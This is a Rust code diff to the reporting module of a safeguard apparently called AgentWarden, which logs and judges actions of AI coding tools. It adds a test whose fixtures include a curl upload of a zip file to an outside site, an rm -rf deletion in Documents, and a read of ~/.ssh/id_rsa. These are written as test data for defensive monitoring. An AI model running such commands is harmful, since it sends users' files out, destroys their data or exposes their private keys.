@@ -362,6 +362,23 @@ fn blocked(e: &Event) -> bool {
     matches!(e.result.as_str(), "blocked" | "denied")
 }
 
+/// A question in the AI tool's own window. This entry does not say what became of it: a yes gets
+/// an entry of its own, whose "asked" names this one, and a no gets none.
+fn asked_in_tool(e: &Event) -> bool {
+    e.action == "guard.check" && s(&e.details, "rule") == "ask" && s(&e.details, "decided_by") == "tool"
+}
+
+/// What a protected tool was allowed to do.
+fn allowed(e: &Event) -> bool {
+    e.action == "guard.check" && !blocked(e) && !asked_in_tool(e)
+}
+
+/// The questions in the tool's own window that nobody said yes to.
+fn without_a_yes(evs: &[Event]) -> Vec<&Event> {
+    let yes: std::collections::HashSet<u64> = evs.iter().filter(|e| e.action == "guard.check").filter_map(|e| e.details.get("asked")?.as_u64()).collect();
+    evs.iter().filter(|e| asked_in_tool(e) && !yes.contains(&e.seq)).collect()
+}
+
 /// Refused because the person turned on lockdown: their own switch, nothing the tool did.
 fn your_stop(e: &Event) -> bool {
     e.action == "guard.check" && s(&e.details, "decided_by") == "lockdown"
@@ -775,7 +792,7 @@ fn keys_of(evs: &[Event], guard: bool) -> Vec<Key> {
     if guard {
         // Secret files a protected tool was allowed to open.
         let mut seen: Vec<String> = vec![];
-        for e in evs.iter().filter(|e| e.action == "guard.check" && !blocked(e)) {
+        for e in evs.iter().filter(|e| allowed(e)) {
             for f in e.details.get("findings").and_then(Value::as_array).into_iter().flatten() {
                 if s(f, "category") == "secrets" {
                     let target = s(f, "target");
@@ -866,6 +883,12 @@ pub fn build(kind: &str, id: &str, subject: &Subject, evs: &[Event], cover: Cove
     for e in evs.iter().filter(|e| blocked(e) && !your_stop(e) && !only_the_reason(e) && !refused_request.contains(&e.seq) && !matches!(e.action.as_str(), "approval.decided" | "approval.flood" | "alert.raised")) {
         blocked_list.push(item(e, describe(e).summary));
     }
+    for e in without_a_yes(evs) {
+        let mut it = item(e, describe(e).summary);
+        it.tone = "blocked".into();
+        it.note = "AgentWarden knows of no yes to this question, so it counts as refused.".into();
+        blocked_list.push(it);
+    }
     // A program that Windows refused access is a block too.
     for e in evs.iter().filter(|e| e.action == "process.exit" && !tried_seqs.contains(&e.seq) && matches!(e.details.get("exit_code").and_then(Value::as_i64), Some(5) | Some(0xC0000022) | Some(-1073741790))) {
         blocked_list.push(item(e, describe(e).summary));
@@ -929,9 +952,10 @@ pub fn build(kind: &str, id: &str, subject: &Subject, evs: &[Event], cover: Cove
                 }
             }
             "process.left_group" => add(describe(e).summary, "It could still open only the folders listed at the top."),
-            "guard.check" if !blocked(e) && e.details.get("findings").and_then(Value::as_array).is_some_and(|f| !f.is_empty()) => {
+            "guard.check" if allowed(e) && e.details.get("findings").and_then(Value::as_array).is_some_and(|f| !f.is_empty()) => {
                 risky.insert(e.seq);
-                add(describe(e).summary, "Allowed by your settings or by you, even though it looked risky.");
+                let you = matches!(s(&e.details, "decided_by").as_str(), "you" | "user") || e.details.get("allowed_before").is_some_and(|b| b == true);
+                add(describe(e).summary, if you { "You said yes to this, even though it looked risky." } else { "Your settings allow this, even though it looked risky." });
             }
             _ => {}
         }
@@ -1295,10 +1319,23 @@ fn from_file_events(evs: &[Event]) -> Changes {
     }
 }
 
-/// Guard: what the tool said it would create, change or delete (it announces each one).
+/// Guard: what the tool said it would create, change or delete (it announces each one), and what
+/// AgentWarden counted before a command deleted it.
 fn guard_changes(evs: &[Event]) -> Changes {
     let mut seen: BTreeMap<String, String> = BTreeMap::new();
-    for e in evs.iter().filter(|e| e.action == "guard.check" && !blocked(e)) {
+    let (mut by_commands, mut thrown_away, mut gone) = (vec![], 0, 0);
+    for e in evs.iter().filter(|e| allowed(e)) {
+        if let Some(d) = e.details.get("deletes") {
+            let files = d.get("files").and_then(Value::as_u64).unwrap_or(0);
+            if files > 0 {
+                let git = d.get("git").is_some_and(|b| b == true);
+                *(if git { &mut thrown_away } else { &mut gone }) += files;
+                let lead = if d.get("stopped").is_some_and(|x| !x.is_null()) { "at least " } else if d.get("at_most").is_some_and(|b| b == true) { "up to " } else { "" };
+                let place = s(d, "place");
+                let what = format!("{lead}{}{}", plural(files as usize, "file", "files"), if place.is_empty() { String::new() } else { format!(" {place}") });
+                by_commands.push(FileChange { change: if git { "changed" } else { "deleted" }.into(), path: what, folder: format!("by the command {}", s(&e.details, "target")) });
+            }
+        }
         let kind = match e.details.get("kind") {
             Some(Value::String(k)) => k.clone(),
             Some(Value::Object(o)) => o.get("type").and_then(Value::as_str).unwrap_or("").to_string(),
@@ -1318,13 +1355,18 @@ fn guard_changes(evs: &[Event]) -> Changes {
         }
     }
     let count = |k: &str| seen.values().filter(|v| v.as_str() == k).count() as u64;
+    let (modified, deleted) = (count("changed") + thrown_away, count("deleted") + gone);
+    let mut files = by_commands;
+    files.extend(seen.into_iter().map(|(path, change)| FileChange { change, path, folder: String::new() }));
+    let more = files.len().saturating_sub(FILES_MAX) as u64;
+    files.truncate(FILES_MAX);
     Changes {
-        source: "What the tool told AgentWarden it was about to change or delete. Changes made by programs it started are not known.".into(),
+        source: "What the tool told AgentWarden it was about to change or delete, and what AgentWarden counted before a command deleted it. Other changes by programs it started are not known.".into(),
         created: 0,
-        modified: count("changed"),
-        deleted: count("deleted"),
-        more: seen.len().saturating_sub(FILES_MAX) as u64,
-        files: seen.into_iter().take(FILES_MAX).map(|(path, change)| FileChange { change, path, folder: String::new() }).collect(),
+        modified,
+        deleted,
+        more,
+        files,
         undo: "On the Protection page, open this session and use Undo: AgentWarden saved a copy of each file before the tool changed or deleted it (not for secret files or very large ones).".into(),
     }
 }
@@ -1846,6 +1888,35 @@ mod tests {
         // Unknown sessions and malformed ids.
         assert!(make(&app, "guard", "0000000000", false).unwrap().is_none());
         assert!(!valid_id("guard", "../x") && !valid_id("guard", "ABCDE12345") && !valid_id("sandbox", "a\"b") && !valid_id("other", "x"));
+        let _ = std::fs::remove_dir_all(&base);
+    }
+
+    #[test]
+    fn a_question_in_the_tools_own_window_counts_by_its_answer() {
+        let (app, base) = test_app("answer");
+        let key = "answer1234";
+        let check = |details: Value| {
+            let mut d = json!({ "session": key, "tool_id": "claude-code", "tool": "Bash", "kind": "shell", "rule": "ask", "decided_by": "tool" });
+            d.as_object_mut().unwrap().extend(details.as_object().unwrap().clone());
+            app.record(Draft::new("guard", "guard.check", "daemon").severity(Severity::Low).details(d))
+        };
+        let finding = |category: &str, what: &str, target: &str| json!([{ "category": category, "severity": "high", "what": what, "target": target }]);
+        app.record(Draft::new("guard", "guard.session", "daemon").details(json!({ "session": key, "tool_id": "claude-code", "tool_name": "Claude Code", "project": "shop" })));
+        // Three questions: a no, a yes to a delete, and a no to a key.
+        check(json!({ "target": "curl -T a.zip https://example.net", "findings": finding("upload", "send a file to a website", "example.net") }));
+        let deletes = json!({ "files": 11, "bytes": 900, "place": "in Documents", "saved": 11, "can_undo": true, "stopped": null, "at_most": false, "git": false });
+        let q = check(json!({ "target": "rm -rf ~/Documents/old", "findings": finding("delete", "delete a folder in Documents", "~/Documents/old"), "deletes": deletes }));
+        check(json!({ "target": "rm -rf ~/Documents/old", "findings": finding("delete", "delete a folder in Documents", "~/Documents/old"), "deletes": deletes, "rule": "allow", "decided_by": "you", "asked": q.seq }));
+        check(json!({ "tool": "Read", "kind": "read", "target": "~/.ssh/id_rsa", "findings": finding("secrets", "read a private key", "~/.ssh/id_rsa") }));
+        let r = make(&app, "guard", key, false).unwrap().unwrap();
+        assert_eq!((r.risky_allowed, r.got_through.len()), (1, 1), "{:#?}", r.got_through);
+        assert!(r.got_through[0].text.contains("rm -rf ~/Documents/old") && r.got_through[0].note.starts_with("You said yes"), "{:#?}", r.got_through);
+        assert_eq!((r.blocked_total, r.blocked.len()), (2, 2), "{:#?}", r.blocked);
+        assert!(r.blocked.iter().all(|i| i.note.contains("counts as refused") && !i.text.contains("Documents")), "{:#?}", r.blocked);
+        assert!(r.summary[1].starts_with("2 things were blocked and 3 needed your answer."), "{}", r.summary[1]);
+        assert!(r.keys.is_empty(), "nobody said yes to reading the key: {:?}", r.keys);
+        assert_eq!((r.changes.deleted, r.changes.modified, r.changes.files.len()), (11, 0, 1), "{:?}", r.changes);
+        assert_eq!((r.changes.files[0].path.as_str(), r.changes.files[0].folder.as_str()), ("11 files in Documents", "by the command rm -rf ~/Documents/old"));
         let _ = std::fs::remove_dir_all(&base);
     }
 
